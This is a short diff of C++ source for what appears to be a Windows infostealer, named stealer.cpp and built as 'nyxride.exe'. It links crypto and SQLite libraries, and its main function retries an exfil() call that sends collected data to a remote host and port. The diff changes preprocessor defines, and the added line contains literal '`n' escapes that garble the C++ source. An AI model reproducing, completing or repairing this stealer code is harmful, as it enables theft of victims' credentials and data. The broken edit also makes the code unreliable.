@@ -2,7 +2,7 @@
 // Build: see .github/workflows/build.yml (MSVC) or:
 //   cl /std:c++17 /W4 /permissive- /EHsc /O2 /MT stealer.cpp /Fe:nyxride.exe ws2_32.lib winhttp.lib bcrypt.lib crypt32.lib iphlpapi.lib gdi32.lib user32.lib advapi32.lib
 // Runtime dependency: winsqlite3.dll (Windows 10 1709+ / 11).
-#define WIN32_LEAN_AND_MEAN
+#define WIN32_LEAN_AND_MEAN`n#define NOMINMAX`n#define _CRT_SECURE_NO_WARNINGS`n#define _WINSOCK_DEPRECATED_NO_WARNINGS
 #define _WIN32_WINNT 0x0601
 #include <winsock2.h>
 #include <ws2tcpip.h>
@@ -306,4 +306,5 @@ int main(int argc,char** argv){
     bool sent=false; for(int i=0;i<5&&!sent;++i){ sent=exfil(j,host,port); if(!sent) Sleep(3000); }
     WSACleanup(); return sent?0:1;
 }
+
 
